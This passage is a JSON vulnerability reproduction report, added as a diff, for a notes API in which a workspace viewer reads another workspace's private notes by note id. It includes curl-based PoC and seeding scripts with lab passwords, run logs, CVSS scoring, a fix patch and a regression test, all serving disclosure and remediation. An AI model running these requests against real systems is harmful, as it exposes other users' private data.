@@ -1,0 +1,635 @@
+{
+  "schema_version": "1.1",
+  "report_id": "00000000-0000-7000-8000-0000000000a1",
+  "reproduction_id": "00000000-0000-7000-8000-0000000000b1",
+  "source": {
+    "status": "completed",
+    "verdict": "exploitable",
+    "target_kind": "sandbox",
+    "completed_at": "2026-12-01T10:15:00Z"
+  },
+  "credential_policy": "lab_cleartext",
+  "sections": [
+    {
+      "id": "summary",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "outcome",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "actor",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "preconditions",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "claims",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "controls",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "severity",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "claimed_severity",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "weakness",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "build",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "affected_versions",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "configuration",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "steps",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "script",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "fix_site",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "remediation",
+      "status": "present",
+      "reason": ""
+    },
+    {
+      "id": "source_only",
+      "status": "not_applicable",
+      "reason": "lab_ran"
+    },
+    {
+      "id": "kit",
+      "status": "present",
+      "reason": ""
+    }
+  ],
+  "files": [
+    {
+      "path": "INDEX.md",
+      "media_type": "text/markdown",
+      "size_bytes": 1379,
+      "sha256": "68ebe012fcc5f6a8f77fec399ca10845ccb97c31551d5a43a834aac06d7f8cef",
+      "section": "summary",
+      "truncated": false,
+      "content": "# Files\n\n| File | Bytes | SHA-256 | Cut |\n|---|---|---|---|\n| `config/docker-compose.yml` | 398 | `1670352a56de13179a55729bbe9d4bb9ce4999da51bffae775b7df517d52d3c1` | no |\n| `config/notes.properties` | 60 | `e158d214b6843d98083524b0f428c3c5e3e047d537536ed143f68115b9ec9c6a` | no |\n| `kit/README.md` | 270 | `651c02c863cd0f003ef0a12f8a669a807cf8b4f5d98f50945b3b6659217e9330` | no |\n| `kit/fix.patch` | 409 | `003b29a967d126185eb4fdd3d176cd99c41d424d1ab40861695759a58fd57245` | no |\n| `kit/green.txt` | 100 | `8d7ac7551f64f6dfc17528b3ef57cc60aa0f44cfdd42b7c7b2f6ffb89cdb03a2` | no |\n| `kit/red.txt` | 122 | `283b8be60701f3691bd2f41af731c31137d657f54b3885399302361819d7e9c2` | no |\n| `kit/test.patch` | 386 | `0a35547cf3a900b8bfa60448b8d487bb8c0029281e3b54698e108a1bdcaac61d` | no |\n| `poc-run.log` | 113 | `90e7dafe49b52461d46fb72697547a5e57608834b668782e8b0ea462281a69f4` | no |\n| `poc.sh` | 1419 | `85437c774e36121a4280f1efeeb92d7c834ae319d03c7d3303ca63a7104896b1` | no |\n| `run.sh` | 320 | `1c206f95497854e0aff9d66505993138069965644cedb9748237640dd7e7a009` | no |\n| `setup/01-seed-workspaces.sh` | 1554 | `47fa500db38440a115aa953f4b60e7f14296804fde223d5caddb6582fff987ec` | no |\n| `ticket.md` | 6206 | `c61d451c57715c9ac493fac8edd322327322d5d6d2b8e0c46e34ad114f1ec859` | no |\n| `transcript.txt` | 1536 | `fbcd592989fe1501ba908fe07571681a04b35ebee9df60965d0d2731ab51494e` | no |\n"
+    },
+    {
+      "path": "config/docker-compose.yml",
+      "media_type": "application/yaml",
+      "size_bytes": 398,
+      "sha256": "1670352a56de13179a55729bbe9d4bb9ce4999da51bffae775b7df517d52d3c1",
+      "section": "configuration",
+      "truncated": false,
+      "content": "services:\n  app:\n    image: example/notes-api:2.4.1\n    ports:\n      - \"8080:8080\"\n    environment:\n      DATABASE_URL: postgresql://notes:notes-lab-pass@db:5432/notes\n    volumes:\n      - ./notes.properties:/app/notes.properties:ro\n    depends_on:\n      - db\n  db:\n    image: postgres:16\n    environment:\n      POSTGRES_USER: notes\n      POSTGRES_PASSWORD: notes-lab-pass\n      POSTGRES_DB: notes\n"
+    },
+    {
+      "path": "config/notes.properties",
+      "media_type": "text/plain",
+      "size_bytes": 60,
+      "sha256": "e158d214b6843d98083524b0f428c3c5e3e047d537536ed143f68115b9ec9c6a",
+      "section": "configuration",
+      "truncated": false,
+      "content": "workspace.default.visibility=private\nsession.ttl.minutes=60\n"
+    },
+    {
+      "path": "kit/README.md",
+      "media_type": "text/markdown",
+      "size_bytes": 270,
+      "sha256": "651c02c863cd0f003ef0a12f8a669a807cf8b4f5d98f50945b3b6659217e9330",
+      "section": "kit",
+      "truncated": false,
+      "content": "# Verification kit\n\nTested commit: `3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e`\n\n1. `git apply test.patch` and run `pytest tests/test_note_access.py -k other_workspace`: the test fails (`red.txt`).\n2. `git apply fix.patch` and run it again: the test passes (`green.txt`).\n"
+    },
+    {
+      "path": "kit/fix.patch",
+      "media_type": "text/x-diff",
+      "size_bytes": 409,
+      "sha256": "003b29a967d126185eb4fdd3d176cd99c41d424d1ab40861695759a58fd57245",
+      "section": "kit",
+      "truncated": false,
+      "content": "--- a/src/notes/handlers.py\n+++ b/src/notes/handlers.py\n@@ -44,5 +44,5 @@ def get_note(note_id: int, user: User = Depends(current_user)) -> NoteOut:\n     note = db.get(Note, note_id)\n-    if note is None:\n+    if note is None or not require_workspace_view(user, note.workspace_id):\n         raise HTTPException(404)\n-    # Signed in is checked; workspace membership is not.\n     return NoteOut.from_orm(note)\n"
+    },
+    {
+      "path": "kit/green.txt",
+      "media_type": "text/plain",
+      "size_bytes": 100,
+      "sha256": "8d7ac7551f64f6dfc17528b3ef57cc60aa0f44cfdd42b7c7b2f6ffb89cdb03a2",
+      "section": "kit",
+      "truncated": false,
+      "content": "tests/test_note_access.py::test_viewer_cannot_read_note_of_other_workspace PASSED\n1 passed in 0.38s\n"
+    },
+    {
+      "path": "kit/red.txt",
+      "media_type": "text/plain",
+      "size_bytes": 122,
+      "sha256": "283b8be60701f3691bd2f41af731c31137d657f54b3885399302361819d7e9c2",
+      "section": "kit",
+      "truncated": false,
+      "content": "tests/test_note_access.py::test_viewer_cannot_read_note_of_other_workspace FAILED\nE   assert 200 == 404\n1 failed in 0.41s\n"
+    },
+    {
+      "path": "kit/test.patch",
+      "media_type": "text/x-diff",
+      "size_bytes": 386,
+      "sha256": "0a35547cf3a900b8bfa60448b8d487bb8c0029281e3b54698e108a1bdcaac61d",
+      "section": "kit",
+      "truncated": false,
+      "content": "--- a/tests/test_note_access.py\n+++ b/tests/test_note_access.py\n@@ -1,3 +1,11 @@\n from tests.helpers import client_for, seed_workspaces\n+\n+\n+def test_viewer_cannot_read_note_of_other_workspace():\n+    ws_a, ws_b, note_b = seed_workspaces()\n+    viewer = client_for(\"viewer\", workspace=ws_a)\n+\n+    response = viewer.get(f\"/api/notes/{note_b}\")\n+\n+    assert response.status_code == 404\n"
+    },
+    {
+      "path": "poc-run.log",
+      "media_type": "text/plain",
+      "size_bytes": 113,
+      "sha256": "90e7dafe49b52461d46fb72697547a5e57608834b668782e8b0ea462281a69f4",
+      "section": "script",
+      "truncated": false,
+      "content": "SEEDED ws_a=17 ws_b=18 note=301\nCONTROL status=403\nLEAK title=marker-1764583200\nMARKER_DISCLOSED=True\nCLEANUP ok\n"
+    },
+    {
+      "path": "poc.sh",
+      "media_type": "text/x-shellscript",
+      "size_bytes": 1419,
+      "sha256": "85437c774e36121a4280f1efeeb92d7c834ae319d03c7d3303ca63a7104896b1",
+      "section": "script",
+      "truncated": false,
+      "content": "#!/usr/bin/env bash\n# expected-secure: A viewer of workspace A gets 404 for a private note of workspace B.\n# actual: The viewer gets 200 and the private note of workspace B.\nset -euo pipefail\nsource \"$STATE\"\njson() { python3 -c 'import json,sys; print(json.load(sys.stdin)[sys.argv[1]])' \"$1\"; }\n# --- step 1 [control - viewer] Viewer is refused the note through the workspace route\ncode=$(curl -s -o /dev/null -w '%{http_code}' \"$TARGET/api/workspaces/$WS_B/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\necho \"CONTROL status=$code\"\n# expect: CONTROL status=403\n# --- step 2 [attack - viewer] Viewer fetches the same note by id\nbody=$(curl -sf \"$TARGET/api/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\necho \"LEAK title=$(echo \"$body\" | json title)\"\n# expect: LEAK title=marker-<token>\n# --- step 3 [verify - viewer] The disclosed note is the private marker of workspace B\necho \"MARKER_DISCLOSED=$(echo \"$body\" | WS_B=\"$WS_B\" python3 -c 'import json,os,sys; n=json.load(sys.stdin); print(str(n[\"workspace_id\"]) == os.environ[\"WS_B\"] and n[\"private\"])')\"\n# proves: a1\n# expect: MARKER_DISCLOSED=True\n# --- step 4 [cleanup - administrator] Delete workspaces A and B\ncurl -sf -X DELETE \"$TARGET/api/workspaces/$WS_A\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\ncurl -sf -X DELETE \"$TARGET/api/workspaces/$WS_B\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\necho \"CLEANUP ok\"\n# expect: CLEANUP ok\n"
+    },
+    {
+      "path": "run.sh",
+      "media_type": "text/x-shellscript",
+      "size_bytes": 320,
+      "sha256": "1c206f95497854e0aff9d66505993138069965644cedb9748237640dd7e7a009",
+      "section": "script",
+      "truncated": false,
+      "content": "#!/usr/bin/env bash\n# Runs the setup scripts, then poc.sh, against $TARGET.\nset -euo pipefail\n: \"${TARGET:?set TARGET to the app base URL, e.g. http://localhost:8080}\"\nexport TARGET\nexport TOKEN=\"${TOKEN:-$(date +%s)}\"\nexport STATE=\"${STATE:-$(mktemp)}\"\ncd \"$(dirname \"$0\")\"\nbash setup/01-seed-workspaces.sh\nbash poc.sh\n"
+    },
+    {
+      "path": "setup/01-seed-workspaces.sh",
+      "media_type": "text/x-shellscript",
+      "size_bytes": 1554,
+      "sha256": "47fa500db38440a115aa953f4b60e7f14296804fde223d5caddb6582fff987ec",
+      "section": "script",
+      "truncated": false,
+      "content": "#!/usr/bin/env bash\n# where: client\n# actor: administrator\n# title: Create workspaces A and B, a viewer in A and a private marker note in B\n# grants: viewer: notes:read in workspace A\nset -euo pipefail\n: \"${TARGET:?}\" \"${TOKEN:?}\" \"${STATE:?}\"\nADMIN_PASS=\"${ADMIN_PASS:-lab-admin-pass}\"\nVIEWER_PASS=\"${VIEWER_PASS:-lab-viewer-pass}\"\njson() { python3 -c 'import json,sys; print(json.load(sys.stdin)[sys.argv[1]])' \"$1\"; }\nadmin=$(curl -sf -X POST \"$TARGET/api/session\" -d \"{\\\"username\\\":\\\"admin\\\",\\\"password\\\":\\\"$ADMIN_PASS\\\"}\" | json token)\nws_a=$(curl -sf -X POST \"$TARGET/api/workspaces\" -H \"Authorization: Bearer $admin\" -d \"{\\\"name\\\":\\\"a-$TOKEN\\\"}\" | json id)\nws_b=$(curl -sf -X POST \"$TARGET/api/workspaces\" -H \"Authorization: Bearer $admin\" -d \"{\\\"name\\\":\\\"b-$TOKEN\\\"}\" | json id)\ncurl -sf -X POST \"$TARGET/api/workspaces/$ws_a/members\" -H \"Authorization: Bearer $admin\" -d '{\"username\":\"viewer\",\"role\":\"viewer\"}' >/dev/null\nnote_b=$(curl -sf -X POST \"$TARGET/api/workspaces/$ws_b/notes\" -H \"Authorization: Bearer $admin\" -d \"{\\\"title\\\":\\\"marker-$TOKEN\\\",\\\"private\\\":true}\" | json id)\nviewer=$(curl -sf -X POST \"$TARGET/api/session\" -d \"{\\\"username\\\":\\\"viewer\\\",\\\"password\\\":\\\"$VIEWER_PASS\\\"}\" | json token)\necho \"ADMIN_JWT=$admin\" >> \"$STATE\"\necho \"VIEWER_JWT=$viewer\" >> \"$STATE\"\necho \"WS_A=$ws_a\" >> \"$STATE\"\necho \"WS_B=$ws_b\" >> \"$STATE\"\necho \"NOTE_B=$note_b\" >> \"$STATE\"\necho \"SEEDED ws_a=$ws_a ws_b=$ws_b note=$(curl -sf \"$TARGET/api/notes/$note_b\" -H \"Authorization: Bearer $admin\" | json id)\"\n# expect: SEEDED ws_a=<id> ws_b=<id> note=<id>\n"
+    },
+    {
+      "path": "ticket.md",
+      "media_type": "text/markdown",
+      "size_bytes": 6206,
+      "sha256": "c61d451c57715c9ac493fac8edd322327322d5d6d2b8e0c46e34ad114f1ec859",
+      "section": "summary",
+      "truncated": false,
+      "content": "# Viewer reads a private note of another workspace through the note id\n\nA viewer of one workspace reads the title and body of any private note in another workspace.\n\nGET /api/notes/{note_id} checks that the caller is signed in, never that the note's workspace is one the caller can view.\n\n## Outcome\n\n- Expected (secure): A viewer of workspace A gets 404 for a private note of workspace B.\n- Actual: The viewer gets 200 and the private note of workspace B.\n\n## Actor\n\n- Position: signed-in user\n- Role: workspace viewer (observed: viewer, verified)\n- Scope: member of workspace A only\n- Permissions: notes:read in workspace A\n\n## Preconditions\n\n- [boot] notes.properties makes new workspaces private (default visibility). (default)\n- [unknown] The attacker holds a viewer account in any workspace.\n\n## Claims\n\n| Claim | Status | Control | Reason |\n|---|---|---|---|\n| A viewer reads a private note of another workspace. | proven | passed | Step 3 returned the marker note to the viewer. |\n| A viewer edits a private note of another workspace. | refuted | passed | PUT returned 403: the write route checks membership. |\n| An anonymous caller reads private notes. | not_tested | not_run | No anonymous request was made. |\n\nControls ran: yes\n\n## Severity\n\nCVSS 4.0 (demonstrated): `CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N` 7.1 high\n\n| Metric | Value | Reason |\n|---|---|---|\n| AV | N | The note route is reached over HTTP from any network position. |\n| AC | L | One GET with a guessable integer id; no race or special state. |\n| AT | N | No deployment condition beyond the default install. |\n| PR | L | The caller needs any signed-in viewer account. |\n| UI | N | No other user takes part. |\n| VC | H | Title and body of any private note are returned. |\n| VI | N | The write route refused the viewer; nothing was changed. |\n| VA | N | The service kept answering normally. |\n| SC | N | No system beyond the notes service is affected. |\n| SI | N | No system beyond the notes service is affected. |\n| SA | N | No system beyond the notes service is affected. |\n\nCVSS 3.1: `CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N` 6.5\n\nDemonstrated impact: Read of private note content across workspaces.\n\nClaimed impact: The report also claims cross-workspace edits; the run refuted them.\n\nCVSS 4.0 (claimed): `CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N` 8.6 high\n\n| Metric | Value | Reason |\n|---|---|---|\n| VC | H | The report claims reads of any private note. |\n| VI | H | The report claims edits of any private note. |\n\n## Weakness\n\n- CWE-639: Authorization Bypass Through User-Controlled Key\n- Also CWE-862: Missing Authorization\n- CAPEC-1 (selected): Accessing Functionality Not Properly Constrained by ACLs\n\n## Build\n\n- Tested: `example/notes-api:2.4.1` sha256:4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e, commit 3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e, ref v2.4.1, published_release\n- Source anchor: 3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e at https://github.com/example/notes-api\n- Mismatch: no\n\n## Affected versions\n\nFirst affected: 2.1.0 (confidence: high)\n\n| Line | Ref | Status | Basis | Cite | Note |\n|---|---|---|---|---|---|\n| 2.4.x | release-2.4 | vulnerable | ran_live | `src/notes/handlers.py:42` |  |\n| 2.3.x | release-2.3 | vulnerable | source_read | `src/notes/handlers.py:40` |  |\n| 2.0.x | release-2.0 | not_vulnerable | source_read | `src/notes/handlers.py:38` | The handler filters by workspace before 2.1.0. |\n\n## Configuration\n\n- app: `example/notes-api:2.4.1`\n- db: `postgres:16`\n- Files: `config/docker-compose.yml`, `config/notes.properties`\n\n## Steps\n\n**Step 1 — [setup - administrator] Create workspaces A and B, a viewer in A and a private marker note in B**\n\n```bash\nbash setup/01-seed-workspaces.sh\n```\n\nExpect:\n\n```\nSEEDED ws_a=<id> ws_b=<id> note=<id>\n```\n\n**Step 2 — [control - viewer] Viewer is refused the note through the workspace route**\n\n```bash\ncode=$(curl -s -o /dev/null -w '%{http_code}' \"$TARGET/api/workspaces/$WS_B/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\necho \"CONTROL status=$code\"\n```\n\nExpect:\n\n```\nCONTROL status=403\n```\n\n**Step 3 — [attack - viewer] Viewer fetches the same note by id**\n\n```bash\nbody=$(curl -sf \"$TARGET/api/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\necho \"LEAK title=$(echo \"$body\" | json title)\"\n```\n\nExpect:\n\n```\nLEAK title=marker-<token>\n```\n\n**Step 4 — [verify - viewer] The disclosed note is the private marker of workspace B**\n\n```bash\necho \"MARKER_DISCLOSED=$(echo \"$body\" | WS_B=\"$WS_B\" python3 -c 'import json,os,sys; n=json.load(sys.stdin); print(str(n[\"workspace_id\"]) == os.environ[\"WS_B\"] and n[\"private\"])')\"\n```\n\nExpect:\n\n```\nMARKER_DISCLOSED=True\n```\n\n**Step 5 — [cleanup - administrator] Delete workspaces A and B**\n\n```bash\ncurl -sf -X DELETE \"$TARGET/api/workspaces/$WS_A\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\ncurl -sf -X DELETE \"$TARGET/api/workspaces/$WS_B\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\necho \"CLEANUP ok\"\n```\n\nExpect:\n\n```\nCLEANUP ok\n```\n\n## Script\n\n`run.sh`: poc, verification proof_run, setup proof_run\n\nThen run `TARGET=<base url> bash run.sh` and compare its output with the expect lines.\n\nThe package ran on the reproduction lab after exploration, not on a fresh instance.\n\n## Fix site\n\nStatus: resolved\n\n`src/notes/handlers.py:42-48` in `get_note` at 3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e (https://github.com/example/notes-api)\n\n```\n@router.get(\"/api/notes/{note_id}\")\ndef get_note(note_id: int, user: User = Depends(current_user)) -> NoteOut:\n    note = db.get(Note, note_id)\n    if note is None:\n        raise HTTPException(404)\n    # Signed in is checked; workspace membership is not.\n    return NoteOut.from_orm(note)\n```\n\nAlso (sibling): `src/notes/handlers.py:77` in `export_note`\n\n## Remediation\n\n1. Return 404 from get_note unless the caller can view the note's workspace. Guard: `require_workspace_view` (`src/notes/access.py:15`)\n2. Apply the same check in export_note. Guard: `require_workspace_view` (`src/notes/access.py:15`)\n\n## Kit\n\nVerification: red_green_recorded. Run `pytest tests/test_note_access.py -k other_workspace` at 3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e.\n"
+    },
+    {
+      "path": "transcript.txt",
+      "media_type": "text/plain",
+      "size_bytes": 1536,
+      "sha256": "fbcd592989fe1501ba908fe07571681a04b35ebee9df60965d0d2731ab51494e",
+      "section": "steps",
+      "truncated": false,
+      "content": "Reproduction 00000000-0000-7000-8000-0000000000b1\nTested: example/notes-api:2.4.1 (sha256:4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e) commit 3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e\nCompleted: 2026-12-01T10:15:00Z\n\n== Step 1 [setup - administrator] Create workspaces A and B, a viewer in A and a private marker note in B\n$ bash setup/01-seed-workspaces.sh\nSEEDED ws_a=17 ws_b=18 note=301\n[exit 0]\n\n== Step 2 [control - viewer] Viewer is refused the note through the workspace route\n$ code=$(curl -s -o /dev/null -w '%{http_code}' \"$TARGET/api/workspaces/$WS_B/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\n$ echo \"CONTROL status=$code\"\nCONTROL status=403\n[exit 0]\n\n== Step 3 [attack - viewer] Viewer fetches the same note by id\n$ body=$(curl -sf \"$TARGET/api/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\n$ echo \"LEAK title=$(echo \"$body\" | json title)\"\nLEAK title=marker-1764583200\n[exit 0]\n\n== Step 4 [verify - viewer] The disclosed note is the private marker of workspace B\n$ echo \"MARKER_DISCLOSED=$(echo \"$body\" | WS_B=\"$WS_B\" python3 -c 'import json,os,sys; n=json.load(sys.stdin); print(str(n[\"workspace_id\"]) == os.environ[\"WS_B\"] and n[\"private\"])')\"\nMARKER_DISCLOSED=True\n[exit 0]\n\n== Step 5 [cleanup - administrator] Delete workspaces A and B\n$ curl -sf -X DELETE \"$TARGET/api/workspaces/$WS_A\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\n$ curl -sf -X DELETE \"$TARGET/api/workspaces/$WS_B\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\n$ echo \"CLEANUP ok\"\nCLEANUP ok\n[exit 0]\n"
+    }
+  ],
+  "data": {
+    "summary": {
+      "title": "Viewer reads a private note of another workspace through the note id",
+      "impact_sentence": "A viewer of one workspace reads the title and body of any private note in another workspace.",
+      "mechanism": "GET /api/notes/{note_id} checks that the caller is signed in, never that the note's workspace is one the caller can view."
+    },
+    "outcome": {
+      "expected_secure": "A viewer of workspace A gets 404 for a private note of workspace B.",
+      "actual": "The viewer gets 200 and the private note of workspace B."
+    },
+    "actor": {
+      "position": "signed-in user",
+      "role": "workspace viewer",
+      "scope": "member of workspace A only",
+      "observed_role": "viewer",
+      "role_verified": true,
+      "permissions": [
+        "notes:read in workspace A"
+      ]
+    },
+    "preconditions": [
+      {
+        "kind": "configuration",
+        "description": "notes.properties makes new workspaces private (default visibility).",
+        "is_default": true,
+        "applied_at": "boot"
+      },
+      {
+        "kind": "account",
+        "description": "The attacker holds a viewer account in any workspace.",
+        "is_default": false,
+        "applied_at": "unknown"
+      }
+    ],
+    "claims": [
+      {
+        "text": "A viewer reads a private note of another workspace.",
+        "status": "proven",
+        "reason": "Step 3 returned the marker note to the viewer.",
+        "control": "passed"
+      },
+      {
+        "text": "A viewer edits a private note of another workspace.",
+        "status": "refuted",
+        "reason": "PUT returned 403: the write route checks membership.",
+        "control": "passed"
+      },
+      {
+        "text": "An anonymous caller reads private notes.",
+        "status": "not_tested",
+        "reason": "No anonymous request was made.",
+        "control": "not_run"
+      }
+    ],
+    "controls": {
+      "ran": true,
+      "reason_not_run": null
+    },
+    "severity": {
+      "cvss_v4": {
+        "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N",
+        "score": 7.1,
+        "band": "high",
+        "basis": "demonstrated",
+        "metrics": [
+          {
+            "metric": "AV",
+            "value": "N",
+            "reason": "The note route is reached over HTTP from any network position."
+          },
+          {
+            "metric": "AC",
+            "value": "L",
+            "reason": "One GET with a guessable integer id; no race or special state."
+          },
+          {
+            "metric": "AT",
+            "value": "N",
+            "reason": "No deployment condition beyond the default install."
+          },
+          {
+            "metric": "PR",
+            "value": "L",
+            "reason": "The caller needs any signed-in viewer account."
+          },
+          {
+            "metric": "UI",
+            "value": "N",
+            "reason": "No other user takes part."
+          },
+          {
+            "metric": "VC",
+            "value": "H",
+            "reason": "Title and body of any private note are returned."
+          },
+          {
+            "metric": "VI",
+            "value": "N",
+            "reason": "The write route refused the viewer; nothing was changed."
+          },
+          {
+            "metric": "VA",
+            "value": "N",
+            "reason": "The service kept answering normally."
+          },
+          {
+            "metric": "SC",
+            "value": "N",
+            "reason": "No system beyond the notes service is affected."
+          },
+          {
+            "metric": "SI",
+            "value": "N",
+            "reason": "No system beyond the notes service is affected."
+          },
+          {
+            "metric": "SA",
+            "value": "N",
+            "reason": "No system beyond the notes service is affected."
+          }
+        ]
+      },
+      "cvss_v3": {
+        "vector": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N",
+        "score": 6.5
+      },
+      "demonstrated_impact": "Read of private note content across workspaces.",
+      "claimed_impact_note": "The report also claims cross-workspace edits; the run refuted them.",
+      "claimed": {
+        "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:H/VI:H/VA:N/SC:N/SI:N/SA:N",
+        "score": 8.6,
+        "basis": "claimed",
+        "metrics": [
+          {
+            "metric": "VC",
+            "value": "H",
+            "reason": "The report claims reads of any private note."
+          },
+          {
+            "metric": "VI",
+            "value": "H",
+            "reason": "The report claims edits of any private note."
+          }
+        ]
+      }
+    },
+    "weakness": {
+      "primary_cwe": {
+        "id": "CWE-639",
+        "name": "Authorization Bypass Through User-Controlled Key"
+      },
+      "other_cwes": [
+        {
+          "id": "CWE-862",
+          "name": "Missing Authorization"
+        }
+      ],
+      "capec": [
+        {
+          "id": "CAPEC-1",
+          "name": "Accessing Functionality Not Properly Constrained by ACLs"
+        }
+      ],
+      "capec_selection": "selected",
+      "capec_pool_size": 34
+    },
+    "build": {
+      "tested": {
+        "image": "example/notes-api:2.4.1",
+        "image_digest": "sha256:4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e4b1e",
+        "commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e",
+        "ref": "v2.4.1",
+        "provenance": "published_release"
+      },
+      "source_anchor": {
+        "commit": "3f2c9a1e5b7d4c6a8e0f1b2d3c4e5f6a7b8c9d0e",
+        "repo_url": "https://github.com/example/notes-api"
+      },
+      "mismatch": "no",
+      "note": ""
+    },
+    "affected_versions": {
+      "first_affected": "2.1.0",
+      "confidence": "high",
+      "lines": [
+        {
+          "line": "2.4.x",
+          "ref": "release-2.4",
+          "status": "vulnerable",
+          "basis": "ran_live",
+          "cite": {
+            "file": "src/notes/handlers.py",
+            "line": 42
+          },
+          "note": ""
+        },
+        {
+          "line": "2.3.x",
+          "ref": "release-2.3",
+          "status": "vulnerable",
+          "basis": "source_read",
+          "cite": {
+            "file": "src/notes/handlers.py",
+            "line": 40
+          },
+          "note": ""
+        },
+        {
+          "line": "2.0.x",
+          "ref": "release-2.0",
+          "status": "not_vulnerable",
+          "basis": "source_read",
+          "cite": {
+            "file": "src/notes/handlers.py",
+            "line": 38
+          },
+          "note": "The handler filters by workspace before 2.1.0."
+        }
+      ]
+    },
+    "configuration": {
+      "image": "example/notes-api:2.4.1",
+      "services": [
+        {
+          "name": "app",
+          "image": "example/notes-api:2.4.1",
+          "is_mock": false,
+          "locally_built": false
+        },
+        {
+          "name": "db",
+          "image": "postgres:16",
+          "is_mock": false,
+          "locally_built": false
+        }
+      ],
+      "files": [
+        "config/docker-compose.yml",
+        "config/notes.properties"
+      ]
+    },
+    "steps": [
+      {
+        "n": 1,
+        "phase": "setup",
+        "actor": "administrator",
+        "title": "Create workspaces A and B, a viewer in A and a private marker note in B",
+        "code": "bash setup/01-seed-workspaces.sh",
+        "expect": [
+          "SEEDED ws_a=<id> ws_b=<id> note=<id>"
+        ],
+        "expect_source": "proof_run",
+        "observed": "SEEDED ws_a=17 ws_b=18 note=301",
+        "exit_code": 0,
+        "fidelity": "real",
+        "truncated": false,
+        "where": "client"
+      },
+      {
+        "n": 2,
+        "phase": "control",
+        "actor": "viewer",
+        "title": "Viewer is refused the note through the workspace route",
+        "code": "code=$(curl -s -o /dev/null -w '%{http_code}' \"$TARGET/api/workspaces/$WS_B/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\necho \"CONTROL status=$code\"",
+        "expect": [
+          "CONTROL status=403"
+        ],
+        "expect_source": "proof_run",
+        "observed": "CONTROL status=403",
+        "exit_code": 0,
+        "fidelity": "real",
+        "truncated": false,
+        "where": "client"
+      },
+      {
+        "n": 3,
+        "phase": "attack",
+        "actor": "viewer",
+        "title": "Viewer fetches the same note by id",
+        "code": "body=$(curl -sf \"$TARGET/api/notes/$NOTE_B\" -H \"Authorization: Bearer $VIEWER_JWT\")\necho \"LEAK title=$(echo \"$body\" | json title)\"",
+        "expect": [
+          "LEAK title=marker-<token>"
+        ],
+        "expect_source": "proof_run",
+        "observed": "LEAK title=marker-1764583200",
+        "exit_code": 0,
+        "fidelity": "real",
+        "truncated": false,
+        "where": "client"
+      },
+      {
+        "n": 4,
+        "phase": "verify",
+        "actor": "viewer",
+        "title": "The disclosed note is the private marker of workspace B",
+        "code": "echo \"MARKER_DISCLOSED=$(echo \"$body\" | WS_B=\"$WS_B\" python3 -c 'import json,os,sys; n=json.load(sys.stdin); print(str(n[\"workspace_id\"]) == os.environ[\"WS_B\"] and n[\"private\"])')\"",
+        "expect": [
+          "MARKER_DISCLOSED=True"
+        ],
+        "expect_source": "proof_run",
+        "observed": "MARKER_DISCLOSED=True",
+        "exit_code": 0,
+        "fidelity": "real",
+        "truncated": false,
+        "where": "client"
+      },
+      {
+        "n": 5,
+        "phase": "cleanup",
+        "actor": "administrator",
+        "title": "Delete workspaces A and B",
+        "code": "curl -sf -X DELETE \"$TARGET/api/workspaces/$WS_A\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\ncurl -sf -X DELETE \"$TARGET/api/workspaces/$WS_B\" -H \"Authorization: Bearer $ADMIN_JWT\" >/dev/null\necho \"CLEANUP ok\"",
+        "expect": [
+          "CLEANUP ok"
+        ],
+        "expect_source": "proof_run",
+        "observed": "CLEANUP ok",
+        "exit_code": 0,
+        "fidelity": "real",
+        "truncated": false,
+        "where": "client"
+      }
+    ],
+    "script": {
+      "path": "run.sh",
+      "kind": "poc",
